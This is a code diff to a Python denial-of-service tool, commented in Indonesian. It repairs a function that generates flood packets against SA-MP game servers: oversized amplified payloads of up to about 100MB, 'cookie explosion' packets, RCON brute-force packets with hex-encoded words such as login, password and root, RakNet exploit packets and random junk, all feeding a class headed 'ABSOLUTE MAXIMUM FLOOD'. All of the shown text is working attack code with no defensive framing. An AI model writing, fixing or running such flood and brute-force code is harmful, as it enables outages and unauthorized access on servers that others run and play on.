@@ -67,19 +67,28 @@ def generate_max_packets():
     packets.extend(original)
     
     # 2. Amplified packets - berbagai ukuran sampai MAX
-    for size in [1024, 2048, 4096, 8192, 16384, 32768, 65536, 131072, 262144, 524288, 1048576, 2097152, 4194304, 8388608, 16777216, 33554432, 67108864, MAX_PAYLOAD_SIZE]:
-        packets.append(codecs.decode("53414d50" + "ff"*size, "hex_codec"))
-        packets.append(codecs.decode("53414d50" + "00"*size, "hex_codec"))
-        packets.append(codecs.decode("53414d50" + "aa"*size, "hex_codec"))
+    for size in [1024, 2048, 4096, 8192, 16384, 32768, 65536, 131072, 262144, 524288, 1048576, 2097152, 4194304, 8388608, 16777216, 33554432, 67108864, 100000000]:
+        if size <= 100000000:  # Max 100MB
+            packets.append(codecs.decode("53414d50" + "ff"*size, "hex_codec"))
+            packets.append(codecs.decode("53414d50" + "00"*size, "hex_codec"))
+            packets.append(codecs.decode("53414d50" + "aa"*size, "hex_codec"))
     
-    # 3. Cookie explosion packets
+    # 3. Cookie explosion packets - FIXED VERSION
     for i in range(1000, 9999):
-        packets.append(codecs.decode(f"081e{hex(i)[2:]}da", "hex_codec"))
+        hex_val = hex(i)[2:].zfill(4)  # Pastikan 4 digit dengan leading zero
+        cookie_str = f"081e{hex_val}da"
+        # Pastikan panjang string genap
+        if len(cookie_str) % 2 == 0:
+            try:
+                packets.append(codecs.decode(cookie_str, "hex_codec"))
+            except:
+                pass
     
     # 4. RCON brute force packets
-    for cmd in ['rcon', 'login', 'password', 'admin', 'root', 'exit', 'ban', 'kick']:
+    for cmd in ['72636f6e', '6c6f67696e', '70617373776f7264', '61646d696e', '726f6f74', '65786974', '62616e', '6b69636b']:  # hex values
         for size in [1024, 2048, 4096]:
-            packets.append(codecs.decode(f"53414d50{cmd.encode().hex()}" + "ff"*size, "hex_codec"))
+            if size <= 100000000:
+                packets.append(codecs.decode(f"53414d50{cmd}" + "ff"*size, "hex_codec"))
     
     # 5. RakNet protocol exploits
     raknet_exploits = [
@@ -98,10 +107,17 @@ def generate_max_packets():
     
     # 6. Random pattern packets
     for _ in range(20):
-        pattern = ''.join([hex(random.randint(0,255))[2:].zfill(2) for _ in range(random.randint(1000, 10000))])
-        packets.append(codecs.decode(pattern, "hex_codec"))
+        length = random.randint(1000, 10000)
+        # Pastikan length genap untuk hex encoding
+        if length % 2 != 0:
+            length += 1
+        pattern = ''.join([format(random.randint(0,255), '02x') for _ in range(length//2)])
+        try:
+            packets.append(codecs.decode(pattern, "hex_codec"))
+        except:
+            pass
     
-    return packets[:MAX_PACKET_VARIANTS]  # Maksimal 100 varian
+    return packets[:100]  # Maksimal 100 varian
 
 # ==============================================
 # ABSOLUTE MAXIMUM FLOOD CLASS
